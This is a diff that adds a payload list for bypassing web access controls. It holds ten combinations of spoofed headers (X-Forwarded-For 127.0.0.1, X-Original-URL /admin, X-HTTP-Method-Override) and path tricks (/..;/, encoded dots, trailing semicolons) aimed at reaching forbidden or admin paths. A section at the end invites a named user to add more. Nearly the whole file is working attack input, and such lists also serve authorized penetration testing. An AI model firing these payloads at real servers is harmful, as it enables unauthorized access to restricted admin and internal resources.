@@ -1,0 +1,20 @@
+﻿===========================================================
+CORE PAYLOADS
+===========================================================
+HEADER=X-Forwarded-For: 127.0.0.1 && PATH=/%2e/{path}
+HEADER=X-Real-IP: 127.0.0.1 && PATH=/{path}/.
+HEADER=X-Original-URL: /admin && METHOD=GET
+HEADER=X-Rewrite-URL: /admin && METHOD=GET
+HEADER=X-Forwarded-Proto: https && HEADER=X-Forwarded-Host: localhost
+HEADER=X-Forwarded-For: 127.0.0.1 && QUERY=?debug=true
+HEADER=X-HTTP-Method-Override: GET && METHOD=POST
+HEADER=X-Forwarded-Host: localhost && PATH=/..;/{path}
+HEADER=X-Custom-IP-Authorization: 127.0.0.1 && PATH=/{path}%2f
+HEADER=Front-End-Https: on && PATH=/{path};/
+
+===========================================================
+CUSTOM APPEND SECTION - HIMANSHU
+===========================================================
+# Add your own payloads below
+# Keep same format
+# One payload per line
